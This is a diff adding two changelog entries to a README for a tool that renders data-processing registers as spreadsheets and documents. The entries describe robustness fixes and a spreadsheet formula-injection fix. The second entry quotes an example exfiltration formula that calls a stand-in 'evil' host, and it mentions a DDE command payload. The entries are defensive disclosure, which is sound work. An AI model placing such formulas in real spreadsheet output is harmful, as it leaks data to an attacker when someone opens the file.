@@ -79,6 +79,32 @@ PyYAML and python-docx from the standard index, stdlib otherwise.
 
 ## Changelog
 
+### v0.10.2
+Robustness patch from an adversarial test pass over the v0.10 surface. A csv sheet that is not
+UTF-8 (e.g. Windows-1252 from an older Excel export) previously crashed `import_xlsx.py` with an
+uncaught `UnicodeDecodeError` traceback; it now fails as a clean exit-1 input error telling the
+user to re-save as UTF-8 ("CSV UTF-8" in Excel) — the never-guess rule applies to encodings too.
+The same pass confirmed (without needing changes): entity-name path traversal stays inside the
+sanitizer; unquoted YAML dates in review fields produce the clean quote-it error; `.inf`/null
+scalars render without tracebacks; corrupted xlsx input fails cleanly; importing the same sheet
+twice is idempotent; and a 300-activity / 40-vendor register validates in ~0.5s and renders both
+formats in ~4s with all rows intact. Suite to 63 named checks.
+
+### v0.10.1
+Security fix (CWE-1236 — spreadsheet formula injection), found by the branch security review and
+confirmed by exploit before fixing. `render_xlsx` wrote semi-trusted register values (activity
+names, purposes, vendor names, gap text) straight into worksheet cells, and openpyxl stores any
+string beginning with `=` as a live formula — so a pasted vendor blurb like
+`=HYPERLINK("https://evil/x?d="&A1,"CRM")` or a `=cmd|...` DDE payload would execute or
+exfiltrate when a DPO or regulator opened the rendered workbook in Excel. The docx path escapes
+into text runs and was never affected — the xlsx path is new in v0.10.0, so no earlier release
+was exposed. Fix: a central `_xlsx_safe` neutralizer apostrophe-guards any cell text beginning
+with `=`, `+`, `-`, `@`, tab or CR/LF (Excel's own literal-text escape, not displayed), routed
+through every cell write in `render_xlsx`; the Security Posture's "values are data, never
+executed" invariant now holds for the workbook too. Pinned by the new
+`xlsx-formula-injection-neutralized` check (no cell may carry `data_type='f'`; the payload must
+survive as text so the record is not silently altered). Suite to 62 named checks.
+
 ### v0.10.0
 Scale-and-coverage release: the four things a *large* register needs (spreadsheet in, spreadsheet
 out, shared vendors, change tracking), six new jurisdiction overlays, a primary-source
